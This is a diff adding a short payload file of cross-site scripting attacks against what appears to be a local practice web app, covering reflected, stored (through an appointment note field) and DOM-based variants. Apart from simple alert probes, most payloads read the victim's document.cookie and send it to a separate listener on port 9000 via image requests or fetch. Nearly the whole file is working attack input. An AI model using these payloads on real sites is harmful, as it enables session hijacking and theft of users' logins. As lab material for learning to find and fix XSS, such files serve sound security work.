@@ -1,0 +1,12 @@
+# Reflected XSS (alert)
+http://127.0.0.1:5000/search?q=<script>alert('reflected')</script>
+
+# Reflected XSS - exfiltrate cookie to listener
+http://127.0.0.1:5000/search?q=<script>new Image().src='http://127.0.0.1:9000/collect?c='+encodeURIComponent(document.cookie)</script>
+
+# Stored XSS (submit via create appointment -> note)
+<script>alert('stored')</script>
+<script>new Image().src='http://127.0.0.1:9000/collect?c='+encodeURIComponent(document.cookie)</script>
+
+# DOM-based XSS (open vulnerable_dom.html with hash)
+http://127.0.0.1:5000/vulnerable_dom#<img src=x onerror="fetch('http://127.0.0.1:9000/collect?d='+encodeURIComponent(document.cookie))">
